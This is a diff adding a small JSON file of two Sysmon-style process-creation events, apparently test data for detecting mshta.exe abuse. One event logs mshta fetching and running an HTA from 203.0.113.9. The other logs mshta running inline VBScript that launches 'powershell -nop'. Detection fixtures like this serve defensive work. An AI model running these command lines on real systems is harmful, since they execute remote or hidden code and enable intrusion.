@@ -1,0 +1,20 @@
+[
+  {
+    "timestamp": "2026-12-22T09:00:00Z",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "CommandLine": "mshta.exe http://203.0.113.9/update.hta",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "CORP\\ayse.yilmaz",
+    "OriginalFileName": "MSHTA.EXE"
+  },
+  {
+    "timestamp": "2026-12-22T09:00:03Z",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\mshta.exe",
+    "CommandLine": "mshta vbscript:Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"powershell -nop\"\":close\")",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "CORP\\ayse.yilmaz",
+    "OriginalFileName": "MSHTA.EXE"
+  }
+]
